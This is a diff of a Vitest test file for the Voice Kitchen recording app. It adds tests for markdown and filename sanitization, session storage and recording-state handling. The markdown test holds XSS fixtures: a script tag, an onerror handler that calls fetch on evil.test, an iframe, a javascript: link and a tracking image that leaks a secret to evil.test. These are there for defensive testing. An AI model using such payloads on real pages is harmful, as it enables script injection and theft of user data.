@@ -30,17 +30,19 @@ vi.hoisted(() => {
 });
 
 import { downsampleWavTo16kMono, encodeStereoWav } from '../src/services/audio/wav-encoder';
+import { sanitizeFilename } from '../src/services/export/text-export';
 import { isValidSessionId, renderSafeMarkdown } from '../src/services/security/sanitize';
 import { applyIflytekWpgs } from '../src/services/stt/chinese-cloud';
-import { startRecordingSession } from '../src/services/recording-controller';
-import { useAppStore } from '../src/store/app-store';
+import { startRecordingSession, stopRecordingSession } from '../src/services/recording-controller';
+import { evaluateCapabilities, useAppStore } from '../src/store/app-store';
 import { useRuntimeStore } from '../src/store/runtime-store';
 
 describe('Voice Kitchen Security & Runtime Resilience', () => {
-  it('sanitizes unsafe HTML/scripts in markdown while preserving safe formatting and safe links', () => {
+  it('sanitizes unsafe HTML/scripts and external tracking images in markdown while keeping safe links', () => {
     const dirty = [
       '# 会议纪要',
       '<script>alert(1)</script>',
+      '<img src="https://evil.test/leak?q=secret" />',
       '<img src="x" onerror="fetch(\'https://evil.test\')" />',
       '<iframe src="https://evil.test"></iframe>',
       '[恶意链接](javascript:alert(2))',
@@ -52,6 +54,7 @@ describe('Voice Kitchen Security & Runtime Resilience', () => {
     expect(safe).not.toContain('<script');
     expect(safe).not.toContain('<iframe');
     expect(safe).not.toContain('onerror');
+    expect(safe).not.toContain('evil.test/leak');
     expect(safe).not.toContain('javascript:');
     expect(safe).toContain('rel="noopener noreferrer"');
   });
@@ -182,5 +185,125 @@ describe('Voice Kitchen Security & Runtime Resilience', () => {
       });
       globalThis.AudioContext = origAudioContext;
     }
+  });
+
+  it('sanitizes filenames across Windows/macOS and excludes sessions from localStorage persistence', () => {
+    expect(sanitizeFilename('录音 14:05 / 测试*?.wav')).toBe('录音 14-05 - 测试-.wav');
+    expect(sanitizeFilename('   ...   ')).toBe('voice-kitchen-export');
+
+    const sid = 'rec-storage-split';
+    useAppStore.getState().upsertSession({
+      id: sid,
+      title: '本地存储隔离',
+      createdAt: Date.now(),
+      durationMs: 5000,
+      sourceLanguage: 'zh-CN',
+      targetLanguage: 'en-US',
+      sampleRate: 48000,
+      channels: 2,
+      hasSystemAudio: false,
+      hasMicAudio: true,
+      segments: [],
+      speakerNames: { me: '我方', remote: '对方' },
+    });
+
+    const persistedRaw = globalThis.localStorage.getItem('voice-kitchen-storage-v1') || '{}';
+    const persisted = JSON.parse(persistedRaw) as { state?: Record<string, unknown> };
+    expect(persisted.state).toBeDefined();
+    expect('sessions' in (persisted.state ?? {})).toBe(false);
+    useAppStore.getState().deleteSession(sid);
+  });
+
+  it('validates iflytek apiKey & custom-api readiness strictly and updates recordingSessionId on stop', async () => {
+    const baseCfg = {
+      enabled: true,
+      apiKey: '',
+      appId: 'appid',
+      apiSecret: 'secret',
+      region: '',
+      endpoint: '',
+      model: '',
+      command: '',
+    };
+    const baseAiCfg = {
+      enabled: false,
+      apiKey: '',
+      endpoint: '',
+      model: '',
+      customFormat: 'openai' as const,
+    };
+
+    // iflytek missing apiKey -> not ready
+    expect(
+      evaluateCapabilities({
+        sttEnabled: true,
+        activeSttId: 'iflytek',
+        sttConfig: baseCfg,
+        aiEnabled: false,
+        activeAiId: 'gemini',
+        aiConfig: baseAiCfg,
+        isDesktop: false,
+      }).sttReady,
+    ).toBe(false);
+
+    // custom-api placeholder/empty -> not ready
+    expect(
+      evaluateCapabilities({
+        sttEnabled: true,
+        activeSttId: 'custom-api',
+        sttConfig: { ...baseCfg, endpoint: '' },
+        aiEnabled: false,
+        activeAiId: 'gemini',
+        aiConfig: baseAiCfg,
+        isDesktop: false,
+      }).sttReady,
+    ).toBe(false);
+
+    // Simulate activeSessionId changed away during recording; stopRecordingSession must still update recordingSessionId
+    const oldId = 'rec-old-history';
+    const activeRecId = 'rec-active-now';
+    useAppStore.getState().upsertSession({
+      id: oldId,
+      title: '旧会话',
+      createdAt: Date.now() - 60000,
+      durationMs: 12000,
+      sourceLanguage: 'zh-CN',
+      targetLanguage: 'en-US',
+      sampleRate: 48000,
+      channels: 2,
+      hasSystemAudio: false,
+      hasMicAudio: true,
+      segments: [],
+      speakerNames: { me: '我方', remote: '对方' },
+    });
+    useAppStore.getState().upsertSession({
+      id: activeRecId,
+      title: '正在录制的会话',
+      createdAt: Date.now(),
+      durationMs: 0,
+      sourceLanguage: 'zh-CN',
+      targetLanguage: 'en-US',
+      sampleRate: 48000,
+      channels: 2,
+      hasSystemAudio: false,
+      hasMicAudio: true,
+      segments: [],
+      speakerNames: { me: '我方', remote: '对方' },
+    });
+    useAppStore.getState().setActiveSessionId(oldId);
+    useRuntimeStore.getState().setRecordingSessionId(activeRecId);
+    useRuntimeStore.getState().setRecordingStatus('recording');
+
+    await stopRecordingSession();
+
+    const oldAfter = useAppStore.getState().sessions.find((s) => s.id === oldId);
+    const activeAfter = useAppStore.getState().sessions.find((s) => s.id === activeRecId);
+    expect(oldAfter?.durationMs).toBe(12000);
+    expect(oldAfter?.wavSizeBytes).toBeUndefined();
+    expect(activeAfter?.wavSizeBytes).toBeGreaterThan(0);
+    expect(useRuntimeStore.getState().recordingStatus).toBe('idle');
+
+    useAppStore.getState().deleteSession(oldId);
+    useAppStore.getState().deleteSession(activeRecId);
   });
 });
